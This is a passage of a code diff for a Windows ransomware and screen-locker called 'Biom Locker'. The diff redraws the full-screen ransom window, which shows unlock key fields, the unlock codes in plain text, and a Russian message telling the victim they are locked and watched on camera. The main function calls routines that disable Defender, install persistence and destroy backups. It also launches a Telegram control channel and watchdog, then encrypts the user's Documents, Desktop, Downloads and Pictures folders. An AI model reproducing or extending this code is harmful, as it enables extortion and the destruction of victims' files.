-                    HBRUSH bg = CreateSolidBrush(RGB(10, 10, 10)); HBRUSH oldb = (HBRUSH)SelectObject(dc, bg);
-                    HPEN pen = CreatePen(PS_SOLID, 2, g_active_field == 0 ? RGB(0, 255, 0) : RGB(100, 0, 0)); HPEN oldp = (HPEN)SelectObject(dc, pen);
-                    Rectangle(dc, boxA.left, boxA.top, boxA.right, boxA.bottom);
-                    SelectObject(dc, oldb); SelectObject(dc, oldp); DeleteObject(bg); DeleteObject(pen);
-                    SetTextColor(dc, RGB(255, 255, 255));
-                    std::wstring maskedA(g_input_admin.size(), L'*');
-                    DrawTextW(dc, maskedA.c_str(), -1, &boxA, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
-
-                    SetTextColor(dc, RGB(255, 200, 0));
-                    RECT rtt = { cx - 200, cy - 50, cx + 200, cy - 30 };
-                    DrawTextW(dc, L"TESTER KEY (WAIT 15 MIN):", -1, &rtt, DT_CENTER | DT_SINGLELINE);
-                    RECT boxT = { cx - 200, cy - 20, cx + 200, cy + 20 };
-                    bg = CreateSolidBrush(RGB(10, 10, 10)); oldb = (HBRUSH)SelectObject(dc, bg);
-                    pen = CreatePen(PS_SOLID, 2, g_active_field == 1 ? RGB(255, 200, 0) : RGB(100, 100, 0)); oldp = (HPEN)SelectObject(dc, pen);
-                    Rectangle(dc, boxT.left, boxT.top, boxT.right, boxT.bottom);
-                    SelectObject(dc, oldb); SelectObject(dc, oldp); DeleteObject(bg); DeleteObject(pen);
-                    SetTextColor(dc, RGB(255, 255, 255));
-                    std::wstring maskedT(g_input_tester.size(), L'*');
-                    DrawTextW(dc, maskedT.c_str(), -1, &boxT, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
-
-                    SetTextColor(dc, RGB(255, 50, 50));
-                    RECT rtu = { cx - 200, cy + 50, cx + 200, cy + 70 };
-                    DrawTextW(dc, L"USER KEY (WAIT 3 HOURS):", -1, &rtu, DT_CENTER | DT_SINGLELINE);
-                    RECT boxU = { cx - 200, cy + 80, cx + 200, cy + 120 };
-                    bg = CreateSolidBrush(RGB(10, 10, 10)); oldb = (HBRUSH)SelectObject(dc, bg);
-                    pen = CreatePen(PS_SOLID, 2, g_active_field == 2 ? RGB(255, 50, 50) : RGB(100, 0, 0)); oldp = (HPEN)SelectObject(dc, pen);
-                    Rectangle(dc, boxU.left, boxU.top, boxU.right, boxU.bottom);
-                    SelectObject(dc, oldb); SelectObject(dc, oldp); DeleteObject(bg); DeleteObject(pen);
-                    SetTextColor(dc, RGB(255, 255, 255));
-                    std::wstring maskedU(g_input_user.size(), L'*');
-                    DrawTextW(dc, maskedU.c_str(), -1, &boxU, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
-
-                    SelectObject(dc, old); DeleteObject(f_lbl);
-                }
-            } else {
+                SetTextColor(dc, RGB(255, 0, 0));
+                HFONT f1 = CreateFontW(56, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                HFONT old = (HFONT)SelectObject(dc, f1);
+                RECT rt = r; rt.top = 60; DrawTextW(dc, L"BIOM LOCKER", -1, &rt, DT_CENTER | DT_SINGLELINE | DT_TOP);
+                SelectObject(dc, old); DeleteObject(f1);
+                
+                SetTextColor(dc, RGB(200, 200, 200));
+                HFONT f2 = CreateFontW(18, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                old = (HFONT)SelectObject(dc, f2);
+                RECT r2 = r; r2.top = 130;
+                DrawTextW(dc, L"СИСТЕМА ЗАБЛОКИРОВАНА. ВАС ВИДНО НА КАМЕРУ.", -1, &r2, DT_CENTER | DT_SINGLELINE);
+                SelectObject(dc, old); DeleteObject(f2);
+                
+                int cx = r.right / 2, cy = r.bottom / 2;
                 SetTextColor(dc, RGB(0, 255, 0));
-                HFONT f3 = CreateFontW(40, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
-                HFONT old = (HFONT)SelectObject(dc, f3);
-                RECT r3 = r; r3.top = r.bottom / 2;
-                DrawTextW(dc, L"DECRYPTION SUCCESSFUL", -1, &r3, DT_CENTER | DT_SINGLELINE);
-                SelectObject(dc, old); DeleteObject(f3);
-                std::thread([]{
-                    std::this_thread::sleep_for(std::chrono::seconds(2));
-                    PostMessageW(g_hwnd, WM_CLOSE, 0, 0);
-                }).detach();
+                HFONT f_lbl = CreateFontW(16, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                old = (HFONT)SelectObject(dc, f_lbl);
+                
+                RECT ra = { cx - 200, cy - 150, cx + 200, cy - 130 }; DrawTextW(dc, L"ADMIN KEY (73829104):", -1, &ra, DT_CENTER | DT_SINGLELINE);
+                RECT boxA = { cx - 200, cy - 120, cx + 200, cy - 80 }; HBRUSH bg = CreateSolidBrush(RGB(10, 10, 10)); HBRUSH oldb = (HBRUSH)SelectObject(dc, bg); HPEN pen = CreatePen(PS_SOLID, 2, g_active_field == 0 ? RGB(0, 255, 0) : RGB(100, 0, 0)); HPEN oldp = (HPEN)SelectObject(dc, pen); Rectangle(dc, boxA.left, boxA.top, boxA.right, boxA.bottom); SelectObject(dc, oldb); SelectObject(dc, oldp); DeleteObject(bg); DeleteObject(pen); SetTextColor(dc, RGB(255, 255, 255)); std::wstring maskedA(g_input_admin.size(), L'*'); DrawTextW(dc, maskedA.c_str(), -1, &boxA, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
+                SetTextColor(dc, RGB(255, 200, 0)); RECT rtt = { cx - 200, cy - 50, cx + 200, cy - 30 }; DrawTextW(dc, L"TESTER KEY (19485726):", -1, &rtt, DT_CENTER | DT_SINGLELINE); RECT boxT = { cx - 200, cy - 20, cx + 200, cy + 20 }; bg = CreateSolidBrush(RGB(10, 10, 10)); oldb = (HBRUSH)SelectObject(dc, bg); pen = CreatePen(PS_SOLID, 2, g_active_field == 1 ? RGB(255, 200, 0) : RGB(100, 100, 0)); oldp = (HPEN)SelectObject(dc, pen); Rectangle(dc, boxT.left, boxT.top, boxT.right, boxT.bottom); SelectObject(dc, oldb); SelectObject(dc, oldp); DeleteObject(bg); DeleteObject(pen); SetTextColor(dc, RGB(255, 255, 255)); std::wstring maskedT(g_input_tester.size(), L'*'); DrawTextW(dc, maskedT.c_str(), -1, &boxT, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
+                SetTextColor(dc, RGB(255, 50, 50)); RECT rtu = { cx - 200, cy + 50, cx + 200, cy + 70 }; DrawTextW(dc, L"USER KEY (50392817):", -1, &rtu, DT_CENTER | DT_SINGLELINE); RECT boxU = { cx - 200, cy + 80, cx + 200, cy + 120 }; bg = CreateSolidBrush(RGB(10, 10, 10)); oldb = (HBRUSH)SelectObject(dc, bg); pen = CreatePen(PS_SOLID, 2, g_active_field == 2 ? RGB(255, 50, 50) : RGB(100, 0, 0)); oldp = (HPEN)SelectObject(dc, pen); Rectangle(dc, boxU.left, boxU.top, boxU.right, boxU.bottom); SelectObject(dc, oldb); SelectObject(dc, oldp); DeleteObject(bg); DeleteObject(pen); SetTextColor(dc, RGB(255, 255, 255)); std::wstring maskedU(g_input_user.size(), L'*'); DrawTextW(dc, maskedU.c_str(), -1, &boxU, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
+                SelectObject(dc, old); DeleteObject(f_lbl);
+            } else {
+                SetTextColor(dc, RGB(0, 255, 0)); HFONT f3 = CreateFontW(40, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas"); HFONT old = (HFONT)SelectObject(dc, f3); RECT r3 = r; r3.top = r.bottom / 2; DrawTextW(dc, L"DECRYPTION SUCCESSFUL", -1, &r3, DT_CENTER | DT_SINGLELINE); SelectObject(dc, old); DeleteObject(f3); std::thread([] { std::this_thread::sleep_for(std::chrono::seconds(2)); PostMessageW(g_hwnd, WM_CLOSE, 0, 0); }).detach();
             }
         } else {
-            SetTextColor(dc, RGB(0, 255, 0));
-            HFONT f = CreateFontW(24, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
-            HFONT old = (HFONT)SelectObject(dc, f);
-            DrawTextW(dc, L"INITIALIZING...", -1, &r, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
-            SelectObject(dc, old); DeleteObject(f);
+            SetTextColor(dc, RGB(0, 255, 0)); HFONT f = CreateFontW(24, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas"); HFONT old = (HFONT)SelectObject(dc, f); DrawTextW(dc, L"INITIALIZING...", -1, &r, DT_CENTER | DT_VCENTER | DT_SINGLELINE); SelectObject(dc, old); DeleteObject(f);
         }
         EndPaint(h, &ps); return 0;
     }
@@ -551,37 +306,18 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
 }
 
 int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
-    CreateMutexW(nullptr, TRUE, L"BiomMutex");
-    if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
+    CreateMutexW(nullptr, TRUE, L"BiomMutex"); if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
     srand((unsigned int)time(NULL));
-
-    BypassDefender(); 
-    InstallPersistence();
-    CollectSystemInfo();
-    DestroyBackups();
-
-    JiggleMouse();
+    BypassDefender(); InstallPersistence(); DestroyBackups();
     std::thread(TelegramLoop).detach();
-    SendTelegramMessage(L"🔔 Винлокер запущен. Бэкапы уничтожены.", true);
-
-    std::thread([]{
-        wchar_t profile[MAX_PATH];
-        if (SUCCEEDED(SHGetFolderPathW(nullptr, CSIDL_PROFILE, nullptr, 0, profile))) {
-            for (auto sub : {L"\\Documents", L"\\Desktop", L"\\Downloads", L"\\Pictures"}) {
-                fs::path p = std::wstring(profile) + sub;
-                std::error_code ec;
-                if (fs::exists(p, ec)) EncryptDirectory(p);
-            }
-        }
-    }).detach();
-
-    WNDCLASSW wc = {0}; wc.lpfnWndProc = WndProc; wc.hInstance = hInst; wc.hCursor = LoadCursor(nullptr, IDC_ARROW); wc.lpszClassName = MAIN_CLASS; RegisterClassW(&wc);
+    std::thread(Watchdog).detach(); 
+    SendTelegramMessage(L"🔔 Винлокер запущен.", true);
     
+    std::thread([] { wchar_t profile[MAX_PATH]; if (SUCCEEDED(SHGetFolderPathW(nullptr, CSIDL_PROFILE, nullptr, 0, profile))) { for (auto sub : {L"\\Documents", L"\\Desktop", L"\\Downloads", L"\\Pictures"}) { fs::path p = std::wstring(profile) + sub; std::error_code ec; if (fs::exists(p, ec)) EncryptDirectory(p); } } }).detach();
+    
+    WNDCLASSW wc = {0}; wc.lpfnWndProc = WndProc; wc.hInstance = hInst; wc.hCursor = LoadCursor(nullptr, IDC_ARROW); wc.lpszClassName = MAIN_CLASS; RegisterClassW(&wc);
     int screenW = GetSystemMetrics(SM_CXSCREEN), screenH = GetSystemMetrics(SM_CYSCREEN);
-    g_hwnd = CreateWindowExW(WS_EX_TOPMOST, MAIN_CLASS, L"Biom Locker", WS_OVERLAPPEDWINDOW | WS_VISIBLE, 0, 0, screenW, screenH, nullptr, nullptr, hInst, nullptr);
+    g_hwnd = CreateWindowExW(WS_EX_TOPMOST, MAIN_CLASS, L"Biom Locker", WS_POPUP | WS_VISIBLE, 0, 0, screenW, screenH, nullptr, nullptr, hInst, nullptr);
     SetTimer(g_hwnd, 1, 100, nullptr);
-
-    MSG msg;
-    while (GetMessage(&msg, nullptr, 0, 0)) { TranslateMessage(&msg); DispatchMessage(&msg); }
-    return 0;
+    MSG msg; while (GetMessage(&msg, nullptr, 0, 0)) { TranslateMessage(&msg); DispatchMessage(&msg); } return 0;
 }
